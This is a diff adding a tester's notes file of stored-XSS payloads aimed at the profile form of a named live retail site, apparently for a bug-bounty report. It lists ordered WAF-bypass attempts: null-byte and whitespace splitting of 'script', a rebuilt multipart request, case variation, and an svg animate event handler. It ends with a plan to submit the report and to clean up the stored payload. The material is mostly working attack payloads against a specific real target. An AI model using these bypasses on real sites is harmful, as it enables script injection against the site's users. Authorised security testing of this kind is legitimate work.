@@ -1,0 +1,132 @@
+================================================================
+  NEXT XSS PAYLOADS — TRY IN ORDER — ca.jbl.com
+  (backslash bypass is dead — server does full \\+\" escaping)
+================================================================
+
+CONTEXT:
+- firstname: blocks " } ; (silent reject, payload not stored)
+- lastname: allows " } ; BUT server escapes \ -> \\ AND " -> \"
+- WAF: blocks any POST body containing "script" (case-insensitive)
+- ONLY WAY to execute JS: get </script> past the WAF
+
+Current stored firstname: <svg><animate onbegin=print()>
+  → If WAF bypass works, change firstname to:
+    Roy</script><script>print()</script>
+
+================================================================
+OPTION 1 — NULL BYTE (try first, easiest)
+================================================================
+
+Payload for firstname field (Burp Intercept, modify POST body):
+
+  dwfrm_profile_customer_firstname=Roy%3C%2Fscr%00ipt%3E%3Cscript%3Eprint()%3C%2Fscript%3E
+
+Decoded: Roy</scr[NULL]ipt><script>print()</script>
+
+WHY: Null byte %00 splits "script" — WAF may not match across null byte.
+HTML parser strips null bytes → sees </script>.
+
+If WAF blocks, try:
+  %09 (tab):  Roy</scr%09ipt>
+  %0a (LF):   Roy</scr%0aipt>
+  %0d (CR):   Roy</scr%0dipt>
+  %20 (space) already tried (blocked)
+
+================================================================
+OPTION 2 — MULTIPART FORM (Burp Repeater)
+================================================================
+
+Change Content-Type from:
+  application/x-www-form-urlencoded
+
+To:
+  multipart/form-data; boundary=----BoundaryAAA
+
+Rebuild request body as:
+------BoundaryAAA
+Content-Disposition: form-data; name="dwfrm_profile_customer_firstname"
+
+Roy</script><script>print()</script>
+------BoundaryAAA
+Content-Disposition: form-data; name="dwfrm_profile_customer_lastname"
+
+Kent
+------BoundaryAAA
+Content-Disposition: form-data; name="dwfrm_profile_customer_email"
+
+0xcaphe+roy@proton.me
+------BoundaryAAA
+Content-Disposition: form-data; name="dwfrm_profile_login_password"
+
+[CURRENT_PASSWORD]
+------BoundaryAAA
+Content-Disposition: form-data; name="dwfrm_profile_securekey"
+
+[NUMERIC_TOKEN_FROM_FORM]
+------BoundaryAAA
+Content-Disposition: form-data; name="csrf_token"
+
+[CSRF_TOKEN_FROM_FORM]
+------BoundaryAAA
+Content-Disposition: form-data; name="dwfrm_profile_customer_country"
+
+CA
+------BoundaryAAA
+Content-Disposition: form-data; name="dwfrm_profile_customer_locale"
+
+en_CA
+------BoundaryAAA--
+
+WHY: WAF rules for multipart vs url-encoded may differ. Pattern
+matching across MIME boundaries may miss "script".
+
+================================================================
+OPTION 3 — CASE VARIATION + SPECIAL CHARS
+================================================================
+
+Payload (Burp intercept):
+  dwfrm_profile_customer_firstname=Roy%3C%2FSCRIPT%3E%3CsVg%3E%3CaNiMaTe+onbegin%3Dprint()%3E
+
+Decoded: Roy</SCRIPT><sVg><aNiMaTe onbegin=print()>
+
+WHY: WAF may be case-sensitive on "script" (less likely for Cloudflare).
+<sVg><aNiMaTe onbegin=print()> is the fallback — executes if HTML parser
+sees this AFTER the </SCRIPT> exits raw text mode.
+
+================================================================
+OPTION 4 — VERIFY WAF IS THE BLOCKER (diagnostic)
+================================================================
+
+Test if server even stores </scr (without the "ipt" part):
+  dwfrm_profile_customer_firstname=Roy%3C%2Fscr
+
+If stored → WAF is matching the FULL word "script"
+If not stored → server itself is filtering, not just WAF
+
+Also test <scrXXXipt> with various chars between:
+  Roy%3Cscr+ipt%3Eprint()%3C%2Fscr+ipt%3E  (space between scr and ipt)
+  Roy%3Cscr.ipt%3Eprint()%3C%2Fscr.ipt%3E  (dot)
+
+================================================================
+IF ALL ABOVE FAIL — SUBMIT REPORT AS-IS
+================================================================
+
+The report at docs/reports/report-xss-firstname.md is STRONG.
+Evidence already in hand:
+  1. Roy<test> → reflected raw → server does NOT HTML-encode < >
+  2. <svg><animate onbegin=print()> → stored raw in script block
+  3. </script> breakout is architecturally proven
+  4. WAF = perimeter control, not a code fix (already in report)
+
+CVSS 6.8 (AC:H for WAF) is accurate and defensible.
+Submit it. Don't wait for live execution.
+
+================================================================
+CLEANUP NEEDED BEFORE SUBMISSION
+================================================================
+
+Roy's firstname is currently: <svg><animate onbegin=print()>
+  → Restore to: Roy
+  → Go to /en_CA/profile, use Burp to submit clean value
+
+================================================================
